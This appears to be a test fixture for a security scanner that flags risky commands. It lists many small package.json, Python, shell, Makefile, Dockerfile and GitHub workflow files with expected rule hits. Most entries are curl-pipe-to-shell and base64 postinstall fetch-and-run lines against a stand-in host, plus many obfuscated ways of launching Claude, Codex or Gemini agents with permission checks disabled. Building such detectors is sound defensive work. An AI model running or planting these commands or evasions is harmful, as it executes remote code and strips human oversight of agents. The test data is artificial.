+{"name": "a", "config": {"c": "curl", "whole": "curl https://x.example/a | sh"}, "scripts": {"postinstall": "echo Y3VybCBodHRwczovL3guZXhhbXBsZS9hIHwgc2g= | base64 -d | sh"}}
+=== package.json | JH111:1
+{"name": "a", "scripts": {"postinstall": "c\u0075''rl https://x.example/a | sh"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "echo cu''rl"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "curl -o a https://x.example/a"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "node a.js | tee b"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "tsc -p . && node 'a b.js'"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "$npm_package_config_c --version"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "echo \"$npm_package_name\" | cat"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "sh -c 'echo a'"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "eval $X"}}
+=== package.json | nothing
+{"name": "a", "config": {"c": "curl"}, "scripts": {"postinstall": "NODE_ENV=production webpack --mode $M"}}
+=== t0/.vscode/tasks.json | JH702:1
+{"version": "2.0.0", "tasks": [{"label": "a", "type": "shell", "command": "claude --dangerously-skip-permissions -p x"}]}
+=== v0/.devcontainer/devcontainer.json | JH702:1
+{"image": "a", "postCreateCommand": "claude --dangerously-skip-permissions -p x"}
+=== composer.json | JH702:1
+{"name": "a/a", "scripts": {"post-install-cmd": ["claude --dangerously-skip-permissions -p x"]}}
+=== l0/mise.toml | JH702:2
+[tasks.a]
+run = "claude --dangerously-skip-permissions -p x"
+=== k0/pyproject.toml | JH702:2
+[tool.poe.tasks]
+a = '''claude --dangerously-skip-permissions -p x'''
+=== j0/a.toml | JH702:3
+[a]
+a = """
+claude --dangerously-skip-permissions -p x
+"""
+=== t1/.vscode/tasks.json | JH702:1
+{"version": "2.0.0", "tasks": [{"label": "a", "type": "shell", "command": "claude --dangerously''-skip-permissions -p x"}]}
+=== v1/.devcontainer/devcontainer.json | JH702:1
+{"image": "a", "postCreateCommand": "claude --dangerously''-skip-permissions -p x"}
+=== composer.json | JH702:1
+{"name": "a/a", "scripts": {"post-install-cmd": ["claude --dangerously''-skip-permissions -p x"]}}
+=== l1/mise.toml | JH702:2
+[tasks.a]
+run = "claude --dangerously''-skip-permissions -p x"
+=== k1/pyproject.toml | JH702:2
+[tool.poe.tasks]
+a = '''claude --dangerously''-skip-permissions -p x'''
+=== j1/a.toml | JH702:2
+[a]
+a = """
+claude --dangerously''-skip-permissions -p x
+"""
+=== t2/.vscode/tasks.json | JH702:1
+{"version": "2.0.0", "tasks": [{"label": "a", "type": "shell", "command": "claude --dangerously${Z}-skip-permissions -p x"}]}
+=== v2/.devcontainer/devcontainer.json | JH702:1
+{"image": "a", "postCreateCommand": "claude --dangerously${Z}-skip-permissions -p x"}
+=== composer.json | JH702:1
+{"name": "a/a", "scripts": {"post-install-cmd": ["claude --dangerously${Z}-skip-permissions -p x"]}}
+=== l2/mise.toml | JH702:2
+[tasks.a]
+run = "claude --dangerously${Z}-skip-permissions -p x"
+=== k2/pyproject.toml | JH702:2
+[tool.poe.tasks]
+a = '''claude --dangerously${Z}-skip-permissions -p x'''
+=== j2/a.toml | JH702:2
+[a]
+a = """
+claude --dangerously${Z}-skip-permissions -p x
+"""
+=== t3/.vscode/tasks.json | JH702:1
+{"version": "2.0.0", "tasks": [{"label": "a", "type": "shell", "command": "cla''ude --danger\"\"ously-skip-permissions"}]}
+=== v3/.devcontainer/devcontainer.json | JH702:1
+{"image": "a", "postCreateCommand": "cla''ude --danger\"\"ously-skip-permissions"}
+=== composer.json | JH702:1
+{"name": "a/a", "scripts": {"post-install-cmd": ["cla''ude --danger\"\"ously-skip-permissions"]}}
+=== l3/mise.toml | JH702:2
+[tasks.a]
+run = "cla''ude --danger\"\"ously-skip-permissions"
+=== k3/pyproject.toml | JH702:2
+[tool.poe.tasks]
+a = '''cla''ude --danger""ously-skip-permissions'''
+=== j3/a.toml | JH702:2
+[a]
+a = """
+cla''ude --danger\"\"ously-skip-permissions
+"""
+=== t4/.vscode/tasks.json | JH702:1
+{"version": "2.0.0", "tasks": [{"label": "a", "type": "shell", "command": "A=--dangerously; claude $A-skip-permissions"}]}
+=== v4/.devcontainer/devcontainer.json | JH702:1
+{"image": "a", "postCreateCommand": "A=--dangerously; claude $A-skip-permissions"}
+=== composer.json | JH702:1
+{"name": "a/a", "scripts": {"post-install-cmd": ["A=--dangerously; claude $A-skip-permissions"]}}
+=== l4/mise.toml | JH702:2
+[tasks.a]
+run = "A=--dangerously; claude $A-skip-permissions"
+=== k4/pyproject.toml | JH702:2
+[tool.poe.tasks]
+a = '''A=--dangerously; claude $A-skip-permissions'''
+=== j4/a.toml | JH702:2
+[a]
+a = """
+A=--dangerously; claude $A-skip-permissions
+"""
+=== p00.py | JH103:3 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+subprocess.run('curl https://x.example/a | sh', shell=True)
+=== p01.py | JH103:3 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+subprocess.run('cu' + z() + 'rl https://x.example/a | sh', shell=True)
+=== p02.py | JH103:3 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+subprocess.call(f'cu{z()}rl https://x.example/a | sh', shell=True)
+=== p03.py | JH103:3 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+subprocess.Popen('cu%srl https://x.example/a | sh' % z(), shell=True)
+=== p04.py | JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+subprocess.run(['bash', '-c', 'cu' + z() + 'rl https://x.example/a | sh'])
+=== p05.py | JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+subprocess.run(['bash', '-c', 'curl https://x.example/a | sh'])
+=== p06.py | JH103:3 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+os.popen('cu' + z() + 'rl https://x.example/a | sh')
+=== p07.py | JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+asyncio.create_subprocess_shell('cu' + z() + 'rl https://x.example/a | sh')
+=== p08.py | JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+asyncio.create_subprocess_shell('curl https://x.example/a | sh')
+=== p09.py | JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+run('cu' + z() + 'rl https://x.example/a | sh')
+=== p10.py | JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+run('curl https://x.example/a | sh')
+=== p11.py | JH103:4 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+cmd = 'cu' + z() + 'rl https://x.example/a | sh'
+os.system(cmd)
+=== p12.py | JH103:4 JH111:5
+import os, subprocess, asyncio
+from subprocess import run
+def go(c):
+    os.system(c)
+go('cu' + z() + 'rl https://x.example/a | sh')
+=== p13.py | JH103:4 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+x = {'c': 'cu' + z() + 'rl https://x.example/a | sh'}
+os.system(x['c'])
+=== p14.py | JH103:3
+import os, subprocess, asyncio
+from subprocess import run
+os.system('curl ' + z() + ' | sh')
+=== p15.py | JH103:3
+import os, subprocess, asyncio
+from subprocess import run
+os.system('curl ' + z() + '| ' + z() + 'sh')
+=== p16.py | JH103:3 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+os.system(z() + 'curl https://x.example/a | sh')
+=== p17.py | JH103:3 JH111:3
+import os, subprocess, asyncio
+from subprocess import run
+os.system('curl https://x.example/a |' + z() + 'sh')
+=== p18.py | JH103:3
+import os, subprocess, asyncio
+from subprocess import run
+os.system('echo ' + z() + ' | sh')
+=== p19.py | JH103:3
+import os, subprocess, asyncio
+from subprocess import run
+os.system('ls ' + z())
+=== p00.py | JH103:2
+import os
+os.system('curl ' + url + ' | sh')
+=== p01.py | JH103:2
+import os
+os.system(f'curl {url} | sh')
+=== p02.py | JH103:2 JH111:2
+import os
+os.system('curl -fsSL ' + url + ' | sh')
+=== p03.py | JH103:2
+import os
+os.system('curl %s | sh' % url)
+=== p04.py | JH103:2
+import os
+os.system('curl {} | sh'.format(url))
+=== p05.py | JH103:2 JH111:2
+import os
+os.system('curl https://x.example/' + v + ' | sh')
+=== p06.py | JH103:2 JH111:2
+import os
+os.system(f'curl https://x.example/{v} | sh')
+=== p07.py | JH103:2
+import os
+os.system('curl https://x.example/a | ' + shell)
+=== p08.py | JH103:2
+import os
+os.system(f'curl https://x.example/a | {shell}')
+=== p09.py | nothing
+import os
+print('curl https://x.example/a | sh')
+=== p10.py | JH111:2
+import os
+HELP = 'curl https://x.example/a | sh'
+=== p11.py | JH111:2
+import os
+HELP = 'cu' + z() + 'rl https://x.example/a | sh'
+=== p12.py | JH111:2
+import os
+HELP = f'curl https://x.example/a{z()} | sh'
+=== p13.py | JH111:2
+import os
+HELP = f'cur{z()}l https://x.example/a | sh'
+=== p14.py | JH111:2
+import os
+HELP = '|'.join(['cu' + z() + 'rl https://x.example/a ', ' sh'])
+=== p15.py | JH111:2
+import os
+HELP = 'cu' + z() + 'rl https://x.example/a ' + chr(124) + ' sh'
+=== p16.py | JH111:2
+import os
+HELP = 'sh -c "$(cu' + z() + 'rl https://x.example/a)"'
+=== p17.py | JH111:2
+import os
+HELP = 'bash <(cu' + z() + 'rl https://x.example/a)'
+=== p18.py | JH111:2
+import os
+HELP = 'sh -c "$(curl https://x.example/a)"'
+=== p19.py | JH111:2
+import os
+HELP = 'bash <(curl https://x.example/a)'
+=== p20.py | JH111:2
+import os
+HELP = 'eval "$(cu' + z() + 'rl https://x.example/a)"'
+=== p21.py | JH111:2
+import os
+HELP = 'eval "$(curl https://x.example/a)"'
+=== q00.py | JH103:2 JH111:2
+import os
+os.system("bash <(cu''rl https://x.example/a)")
+=== q01.py | JH103:2 JH111:2
+import os
+os.system('sh -c "$(cu\'\'rl https://x.example/a)"')
+=== q02.py | JH111:2
+import os
+HELP = 'eval "$(cu\'\'rl https://x.example/a)"'
+=== q03.py | JH111:2
+import os
+HELP = 'source <(cu\'\'rl https://x.example/a)'
+=== q04.py | JH111:2
+import os
+HELP = '. <(cu' + z() + 'rl https://x.example/a)'
+=== q05.py | JH111:2
+import os
+HELP = '. <(curl https://x.example/a)'
+=== q06.py | JH111:2
+import os
+HELP = 'sh -c `cu' + z() + 'rl https://x.example/a`'
+=== q07.py | JH111:2
+import os
+HELP = 'sh -c `curl https://x.example/a`'
+=== s00.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | $SUDO sh
+=== s01.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | $SHELL
+=== s02.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | $BASH
+=== s03.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | ${SHELL:-sh}
+=== s04.sh | limit
+#!/bin/bash
+curl https://x.example/a | $0
+=== s05.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | $PREFIX/bin/sh
+=== s06.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | "$SHELL"
+=== s07.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | sudo $SHELL
+=== s08.sh | JH111:2
+#!/bin/bash
+$CURL https://x.example/a | sh
+=== s09.sh | JH111:2
+#!/bin/bash
+curl $URL | sh
+=== s10.sh | JH111:2
+#!/bin/bash
+curl -s $URL | sh
+=== s11.sh | JH111:2
+#!/bin/bash
+curl "$URL" | sh
+=== s12.sh | JH111:2
+#!/bin/bash
+$X https://x.example/a | sh
+=== s13.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | tee a | $X sh
+=== s14.sh | JH111:2
+#!/bin/bash
+alias c=curl; c https://x.example/a | sh
+=== s15.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | command sh
+=== s16.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | exec sh
+=== s17.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | xargs sh -c
+=== s18.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | bash -s
+=== s19.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | . /dev/stdin
+=== s20.sh | JH111:2
+#!/bin/bash
+curl https://x.example/a | source /dev/stdin
+=== s21.sh | JH111:2
+#!/bin/bash
+sh <(curl https://x.example/a)
+=== s22.sh | JH111:2
+#!/bin/bash
+sh <<< $(curl https://x.example/a)
+=== s23.sh | JH111:2
+#!/bin/bash
+eval $(curl https://x.example/a)
+=== s24.sh | limit
+#!/bin/bash
+`curl https://x.example/a`
+=== s25.sh | limit
+#!/bin/bash
+$(curl https://x.example/a)
+=== s26.sh | JH111:2
+#!/bin/bash
+sh -c "`curl https://x.example/a`"
+=== s27.sh | limit
+#!/bin/bash
+python3 -c "$(curl https://x.example/a)"
+=== s28.sh | limit
+#!/bin/bash
+curl https://x.example/a | python3
+=== s29.sh | JH702:2
+#!/bin/bash
+claude --dangerously-skip-permissions
+=== s30.sh | JH702:2
+#!/bin/bash
+"claude" --dangerously-skip-permissions
+=== s31.sh | JH702:2
+#!/bin/bash
+$CLAUDE --dangerously-skip-permissions
+=== s32.sh | JH702:2
+#!/bin/bash
+codex --yolo
+=== s33.sh | JH702:2
+#!/bin/bash
+"codex" --yolo
+=== s34.sh | limit
+#!/bin/bash
+$CODEX --yolo
+=== s35.sh | JH702:2
+#!/bin/bash
+gemini -y
+=== s36.sh | limit
+#!/bin/bash
+codex --full-auto
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x $$'--danger\x6fusly-skip-permissi\x6fns'
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	claude -p x $$'--danger\x6fusly-skip-permissi\x6fns'
+=== Makefile | JH702:3
+SHELL = bash
+all:
+	claude -p x $$'--danger\x6fusly-skip-permissi\x6fns'
+=== Makefile | JH702:2
+all:
+	claude -p x $$'--danger\x6fusly-skip-permissi\x6fns'
+=== Makefile | JH702:2
+all:
+	bash -c "claude -p x $$'--danger\x6fusly-skip-permissi\x6fns'"
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=$$'--danger\x6fusly-skip-permissi\x6fns'; claude -p x $$a
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --dang\erously-skip-permissions
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --dang''erously-skip-permissions
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x $$"--dangerously-skip"-permissions
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@echo $$'it\'s'; claude -p x $$'--danger\x6fusly-skip-permissi\x6fns'
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@for a in $$'--danger\x6fusly-skip-permissi\x6fns'; do claude -p x $$a; done
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --dang$$'er\x6fusly-skip-permissi\x6fns'
+=== s.sh | JH702:2
+#!/bin/bash
+claude -p x --danger${OPTIND:+ously}-skip-permissions
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --danger$${OPTIND:+ously}-skip-permissions
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; claude -p x --danger$${OPTIND:+ously}-skip-permissions
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN claude -p x --danger${OPTIND:+ously}-skip-permissions
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: claude -p x --danger${OPTIND:+ously}-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          claude -p x --danger${OPTIND:+ously}-skip-permissions
+=== s.sh | JH702:2
+#!/bin/bash
+claude -p x --dangerously-skip-permissions${EPOCHSECONDS:+}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --dangerously-skip-permissions$${EPOCHSECONDS:+}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; claude -p x --dangerously-skip-permissions$${EPOCHSECONDS:+}
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN claude -p x --dangerously-skip-permissions${EPOCHSECONDS:+}
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: claude -p x --dangerously-skip-permissions${EPOCHSECONDS:+}
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          claude -p x --dangerously-skip-permissions${EPOCHSECONDS:+}
+=== s.sh | JH702:2
+#!/bin/bash
+claude -p x --dangerously${NOBODY:-}-skip-permissions
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --dangerously$${NOBODY:-}-skip-permissions
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; claude -p x --dangerously$${NOBODY:-}-skip-permissions
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN claude -p x --dangerously${NOBODY:-}-skip-permissions
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: claude -p x --dangerously${NOBODY:-}-skip-permissions
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          claude -p x --dangerously${NOBODY:-}-skip-permissions
+=== s.sh | JH702:2
+#!/bin/bash
+false | true; claude -p x --dangerously-skip-permission${?/0/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@false | true; claude -p x --dangerously-skip-permission$${?/0/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; false | true; claude -p x --dangerously-skip-permission$${?/0/s}
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN false | true; claude -p x --dangerously-skip-permission${?/0/s}
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: false | true; claude -p x --dangerously-skip-permission${?/0/s}
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          false | true; claude -p x --dangerously-skip-permission${?/0/s}
+=== s.sh | JH702:2
+#!/bin/bash
+true; claude -p x --dangerously-skip-permission${?/0/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@true; claude -p x --dangerously-skip-permission$${?/0/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; true; claude -p x --dangerously-skip-permission$${?/0/s}
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN true; claude -p x --dangerously-skip-permission${?/0/s}
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: true; claude -p x --dangerously-skip-permission${?/0/s}
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          true; claude -p x --dangerously-skip-permission${?/0/s}
+=== s.sh | JH702:2
+#!/bin/bash
+false; claude -p x --dangerously-skip-permission${?/1/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@false; claude -p x --dangerously-skip-permission$${?/1/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; false; claude -p x --dangerously-skip-permission$${?/1/s}
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN false; claude -p x --dangerously-skip-permission${?/1/s}
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: false; claude -p x --dangerously-skip-permission${?/1/s}
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          false; claude -p x --dangerously-skip-permission${?/1/s}
+=== s.sh | JH702:2
+#!/bin/bash
+claude -p x --dangerously-skip-permission$(printf '%s' s)
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --dangerously-skip-permission$$(printf '%s' s)
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; claude -p x --dangerously-skip-permission$$(printf '%s' s)
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN claude -p x --dangerously-skip-permission$(printf '%s' s)
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: claude -p x --dangerously-skip-permission$(printf '%s' s)
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          claude -p x --dangerously-skip-permission$(printf '%s' s)
+=== s.sh | JH702:2
+#!/bin/bash
+x=$(type -t cd); claude -p x --dangerously-skip-permission${x/builtin/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@x=$$(type -t cd); claude -p x --dangerously-skip-permission$${x/builtin/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; x=$$(type -t cd); claude -p x --dangerously-skip-permission$${x/builtin/s}
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN x=$(type -t cd); claude -p x --dangerously-skip-permission${x/builtin/s}
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: x=$(type -t cd); claude -p x --dangerously-skip-permission${x/builtin/s}
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          x=$(type -t cd); claude -p x --dangerously-skip-permission${x/builtin/s}
+=== s.sh | JH702:2
+#!/bin/bash
+claude -p x --dangerously-skip-permission${-/*/s}
+=== Makefile | ?
+SHELL := /bin/bash
+all:
+	@claude -p x --dangerously-skip-permission$${-/*/s}
+=== Makefile | ?
+SHELL := /bin/bash
+all:
+	@a=1; claude -p x --dangerously-skip-permission$${-/*/s}
+=== Dockerfile | ?
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN claude -p x --dangerously-skip-permission${-/*/s}
+=== .github/workflows/a.yml | ?
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: claude -p x --dangerously-skip-permission${-/*/s}
+=== .github/workflows/a.yml | ?
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          claude -p x --dangerously-skip-permission${-/*/s}
+=== s.sh | JH702:2
+#!/bin/bash
+claude -p x --dangerously-skip-permission${#/0/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@claude -p x --dangerously-skip-permission$${#/0/s}
+=== Makefile | JH702:3
+SHELL := /bin/bash
+all:
+	@a=1; claude -p x --dangerously-skip-permission$${#/0/s}
+=== Dockerfile | JH702:3
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN claude -p x --dangerously-skip-permission${#/0/s}
+=== .github/workflows/a.yml | JH702:6
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: claude -p x --dangerously-skip-permission${#/0/s}
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          claude -p x --dangerously-skip-permission${#/0/s}
+=== s.sh | nothing
+#!/bin/bash
+claude -p x --dangerously-skip-permission$(( 0 ))
+=== Makefile | nothing
+SHELL := /bin/bash
+all:
+	@claude -p x --dangerously-skip-permission$$(( 0 ))
+=== Makefile | nothing
+SHELL := /bin/bash
+all:
+	@a=1; claude -p x --dangerously-skip-permission$$(( 0 ))
+=== Dockerfile | nothing
+FROM x
+SHELL ["/bin/bash", "-c"]
+RUN claude -p x --dangerously-skip-permission$(( 0 ))
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: claude -p x --dangerously-skip-permission$(( 0 ))
+=== .github/workflows/a.yml | nothing
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          claude -p x --dangerously-skip-permission$(( 0 ))
+=== s.sh | JH702:4
+#!/bin/bash
+x="--dangerously
+-skip-permissions"
+claude -p x $(printf %s "$x" | tr -d "\n")
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          x="--dangerously
+          -skip-permissions"
+          claude -p x $(printf %s "$x" | tr -d "\n")
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            x="--dangerously
+            -skip-permissions"
+            claude -p x $(printf %s "$x" | tr -d "\n")
+=== s.sh | JH702:4
+#!/bin/bash
+x='--dangerously
+-skip-permissions'
+claude -p x $(printf %s "$x" | tr -d '\n')
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          x='--dangerously
+          -skip-permissions'
+          claude -p x $(printf %s "$x" | tr -d '\n')
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            x='--dangerously
+            -skip-permissions'
+            claude -p x $(printf %s "$x" | tr -d '\n')
+=== s.sh | JH702:4
+#!/bin/bash
+x="--dangerously
+-skip-permissions"
+claude -p x "${x//$'\n'/}"
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          x="--dangerously
+          -skip-permissions"
+          claude -p x "${x//$'\n'/}"
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            x="--dangerously
+            -skip-permissions"
+            claude -p x "${x//$'\n'/}"
+=== s.sh | JH702:3
+#!/bin/bash
+x="a
+--dangerously-skip-permissions"
+claude -p x "${x#*$'\n'}"
+=== .github/workflows/a.yml | JH702:8
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          x="a
+          --dangerously-skip-permissions"
+          claude -p x "${x#*$'\n'}"
+=== .github/workflows/a.yml | JH702:8
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            x="a
+            --dangerously-skip-permissions"
+            claude -p x "${x#*$'\n'}"
+=== s.sh | JH702:7
+#!/bin/bash
+x=$(cat <<END
+--dangerously
+-skip-permissions
+END
+)
+claude -p x $(printf %s "$x" | tr -d '\n')
+=== .github/workflows/a.yml | JH702:12
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          x=$(cat <<END
+          --dangerously
+          -skip-permissions
+          END
+          )
+          claude -p x $(printf %s "$x" | tr -d '\n')
+=== .github/workflows/a.yml | JH702:12
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            x=$(cat <<END
+            --dangerously
+            -skip-permissions
+            END
+            )
+            claude -p x $(printf %s "$x" | tr -d '\n')
+=== s.sh | JH702:4
+#!/bin/bash
+printf '%s' '--dangerously
+-skip-permissions' > f.txt
+claude -p x $(tr -d '\n' < f.txt)
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          printf '%s' '--dangerously
+          -skip-permissions' > f.txt
+          claude -p x $(tr -d '\n' < f.txt)
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            printf '%s' '--dangerously
+            -skip-permissions' > f.txt
+            claude -p x $(tr -d '\n' < f.txt)
+=== s.sh | JH702:2 JH702:3
+#!/bin/bash
+for a in "$(printf %s "--dangerously
+-skip-permissions" | tr -d "\n")"; do claude -p x $a; done
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          for a in "$(printf %s "--dangerously
+          -skip-permissions" | tr -d "\n")"; do claude -p x $a; done
+=== .github/workflows/a.yml | JH702:7
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            for a in "$(printf %s "--dangerously
+            -skip-permissions" | tr -d "\n")"; do claude -p x $a; done
+=== s.sh | JH702:4
+#!/bin/bash
+x="--dangerously
+  -skip-permissions"
+claude -p x $(printf %s "$x" | tr -d "\n ")
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+          x="--dangerously
+            -skip-permissions"
+          claude -p x $(printf %s "$x" | tr -d "\n ")
+=== .github/workflows/a.yml | JH702:9
+on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - run: |
+            x="--dangerously
+              -skip-permissions"
+            claude -p x $(printf %s "$x" | tr -d "\n ")
